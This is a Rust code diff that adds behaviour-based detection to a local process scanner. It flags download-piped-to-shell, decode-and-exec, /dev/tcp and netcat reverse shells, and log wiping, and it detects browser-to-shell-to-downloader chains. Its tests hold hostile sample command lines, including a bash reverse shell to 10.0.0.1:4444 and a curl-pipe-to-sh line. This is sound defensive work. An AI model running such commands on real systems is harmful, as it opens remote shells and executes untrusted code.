@@ -71,6 +71,81 @@ pub fn read_procs() -> Vec<ProcInfo> {
     out
 }
 
+
+/// Telemetry sequence heuristics (Angel round): judge process *behavior*
+/// from cmdline + ancestry, not just file bytes. Privacy: everything is
+/// read from local /proc, scored locally, printed locally. No telemetry
+/// leaves the box, nothing is uploaded, no history is stored.
+pub fn lolbin_findings(cmdline: &str) -> Vec<Finding> {
+    let c = cmdline.to_lowercase();
+    let mut out = Vec::new();
+    let download = c.contains("curl ") || c.contains("wget ")
+        || c.contains("certutil") || c.contains("bitsadmin")
+        || c.contains("aria2c") || c.contains("python") && c.contains("urllib")
+        || c.contains("perl -e") && c.contains("lwp");
+    let pipe_shell = c.contains("| sh") || c.contains("|sh")
+        || c.contains("| bash") || c.contains("|bash");
+    if download && pipe_shell {
+        out.push(Finding::new("behavior.download-pipe-shell", Category::Behavior, 25,
+            format!("download piped into shell: {}", cmdline)));
+    }
+    if (c.contains("base64 -d") || c.contains("base64 --decode")
+        || c.contains("openssl enc -d") || c.contains("xxd -r"))
+        && (pipe_shell || c.contains("eval") || c.contains("chmod +x")) {
+        out.push(Finding::new("behavior.decode-exec", Category::Behavior, 25,
+            format!("decode feeding exec: {}", cmdline)));
+    }
+    if c.contains("/dev/tcp/") {
+        out.push(Finding::new("behavior.dev-tcp-shell", Category::Behavior, 25,
+            format!("/dev/tcp shell shape: {}", cmdline)));
+    }
+    if c.contains("nc -e") || c.contains("ncat -e") || c.contains("socat exec") {
+        out.push(Finding::new("behavior.netcat-exec", Category::Behavior, 25,
+            format!("netcat/socat exec shell: {}", cmdline)));
+    }
+    if (c.contains("chmod +x") || c.contains("chmod 777"))
+        && (c.contains("/tmp/") || c.contains("/dev/shm/")) {
+        out.push(Finding::new("behavior.chmod-writable-exec", Category::Behavior, 15,
+            format!("chmod +x on writable-dir file: {}", cmdline)));
+    }
+    if c.contains("history -c") || c.contains("unset histfile")
+        || c.contains("rm -rf /var/log") || c.contains("shred /var/log") {
+        out.push(Finding::new("behavior.anti-forensics", Category::Behavior, 15,
+            format!("history/log destruction shape: {}", cmdline)));
+    }
+    out
+}
+
+/// Ancestry sequence: browser/office -> shell -> download tool is the
+/// classic drive-by chain; each hop alone is weak, the sequence is not.
+pub fn sequence_findings(p: &ProcInfo, by_pid: &std::collections::HashMap<u32, &ProcInfo>) -> Vec<Finding> {
+    let mut out = Vec::new();
+    let is_shell = |n: &str| ["sh","bash","dash","zsh","fish"].contains(&n);
+    let is_spawner = |n: &str| ["firefox","chrome","chromium","soffice","libreoffice",
+        "nginx","apache2","httpd","thunderbird"].iter().any(|s| n.contains(s));
+    let is_download = |p: &ProcInfo| ["curl","wget","aria2c","certutil","bitsadmin"]
+        .contains(&p.comm.as_str());
+    if let Some(parent) = by_pid.get(&p.ppid) {
+        if is_download(p) && is_shell(&parent.comm) {
+            if let Some(grand) = by_pid.get(&parent.ppid) {
+                if is_spawner(&grand.comm) {
+                    out.push(Finding::new("behavior.browser-shell-download",
+                        Category::Behavior, 30,
+                        format!("{} -> {} -> {} download chain (drive-by shape)",
+                            grand.comm, parent.comm, p.comm)));
+                }
+            }
+        }
+        if is_shell(&p.comm) && is_spawner(&parent.comm)
+            && !lolbin_findings(&p.cmdline).is_empty() {
+            out.push(Finding::new("behavior.spawner-shell-lolbin",
+                Category::Behavior, 20,
+                format!("shell from {} running LOLBin cmdline", parent.comm)));
+        }
+    }
+    out
+}
+
 pub fn scan_procs() -> Vec<Verdict> {
     let procs = read_procs();
     let by_pid: std::collections::HashMap<u32, &ProcInfo> =
@@ -118,6 +193,8 @@ pub fn scan_procs() -> Vec<Verdict> {
                     format!("shell {} spawned by {} (pid {})", p.comm, parent.comm, parent.pid)));
             }
         }
+        v.findings.extend(lolbin_findings(&p.cmdline));
+        v.findings.extend(sequence_findings(p, &by_pid));
         // RWX / anonymous executable mappings.
         if let Ok(maps) = std::fs::read_to_string(format!("/proc/{}/maps", p.pid)) {
             let mut rwx = 0; let mut anon_x = 0;
@@ -287,4 +364,23 @@ mod tests {
     }
     #[test] fn net_snapshot_runs() { let _ = net_snapshot(); }
     #[test] fn persistence_runs() { let _ = audit_persistence(); }
+    #[test] fn lolbin_cmdlines() {
+        assert!(!lolbin_findings("sh -c curl -s http://x.invalid/a | sh").is_empty());
+        assert!(!lolbin_findings("bash -c echo aGk= | base64 -d | bash").is_empty());
+        assert!(!lolbin_findings("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1").is_empty());
+        assert!(lolbin_findings("curl -o file.tar.gz https://example.com/f").is_empty());
+        assert!(lolbin_findings("ls -la /home").is_empty());
+    }
+    #[test] fn sequence_browser_shell_download() {
+        let mk = |pid, ppid, comm: &str| ProcInfo { pid, ppid, comm: comm.into(),
+            exe: format!("/usr/bin/{}", comm), cmdline: comm.into() };
+        let procs = [mk(1,0,"firefox"), mk(2,1,"bash"), mk(3,2,"curl")];
+        let by: std::collections::HashMap<u32,&ProcInfo> =
+            procs.iter().map(|p| (p.pid,p)).collect();
+        assert!(!sequence_findings(&procs[2], &by).is_empty());
+        let benign = [mk(1,0,"bash"), mk(2,1,"curl")];
+        let by2: std::collections::HashMap<u32,&ProcInfo> =
+            benign.iter().map(|p| (p.pid,p)).collect();
+        assert!(sequence_findings(&benign[1], &by2).is_empty());
+    }
 }
